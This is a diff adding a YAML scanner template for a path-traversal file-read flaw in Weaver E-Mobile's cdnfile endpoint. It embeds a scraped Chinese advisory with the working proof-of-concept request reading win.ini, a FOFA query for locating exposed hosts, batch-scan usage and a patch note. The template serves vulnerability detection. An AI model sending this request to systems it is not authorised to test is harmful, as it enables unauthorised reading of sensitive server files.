@@ -1,0 +1,177 @@
+Id:
+VulnIde: 'vuln-Tss-0942-3'
+Name: '【Nday】某微*-Mobile cdnfile 任意文件读取漏洞【附poc】'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/client/cdnfile/1C/Windows/win.ini?windows'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      for 16-bit app support
+      [fonts]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】【Nday】某微*-Mobile cdnfile 任意文件读取漏洞【附poc】
+
+
+
+
+
+  原创
+
+
+
+  阿诺
+
+
+
+
+
+
+
+  苏诺木安全团队 
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+  免责声明：本文仅用于技术学习和讨论。请勿使用本文所提供的内容及相关技术从事非法活动，若利用本文提供的内容或工具造成任何直接或间接的后果及损失，均由使用者本人负责，所产生的一切不良后果均与文章作者及本账号无关。
+
+  fofa
+
+  app
+  =
+  "泛微-EMobile"
+
+  一、漏洞简述
+
+  某微-*Mobile是一款专为移动办公设计的企业级应用，旨在提升组织的工作效率和协同能力。它提供了丰富的功能，如流程审批、日程管理、任务分配和即时通讯，支持多种移动设备和操作系统，确保用户可以随时随地访问和管理工作信息。通过与泛微其他系统的无缝集成，*Mobile帮助企业实现数字化转型，优化业务流程，提高决策效率。
+  其接口
+
+  cdnfile
+
+  存在SSRF漏洞
+
+  ，攻击者可通过该漏洞获取系统敏感文件信息。
+
+  二、漏洞检测poc
+
+  GET
+
+  /client/cdnfile/1C/Windows/win.ini?windows
+  HTTP/1.1
+
+  Host
+  : x.x.x.x
+
+  User-Agent
+  : Mozilla/5.0 (Windows NT 6.1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/41.0.2228.0 Safari/537.36
+
+  Connection
+  : close
+
+  三、漏洞检测脚本
+
+  安全测试人员可通过该脚本进行探测自身服务是否存在此漏洞：
+
+  https://github.com/ATonysan/poc-exp/blob/main/E-Mobile_cdnfile_ArbiraryFileRead.py
+
+  批量检测:
+
+  python 
+
+  E-Mobile_cdnfile_ArbiraryFileRead.py
+
+  -f url.txt
+
+  单个url检测漏洞:
+
+  python 
+
+  E-Mobile_cdnfile_ArbiraryFileRead.py
+
+  -u url
+
+  四、修复
+
+  官方已更新补丁，请升级至最新版本。
+
+
+
+  var first_sceen__time = (+new Date());
+  if ("" == 1 && document.getElementById('js_content')) {
+  document.getElementById('js_content').addEventListener("selectstart",func
+  【判定依据】响应体出现 `for 16-bit app support`、`[fonts]`（Windows win.ini 段标记）——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-18733）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/ATonysan/poc-exp/blob/main/E-Mobile_cdnfile_ArbiraryFileRead.py'
+PocType: yaml
+PocNum: 1
+Hash: ""
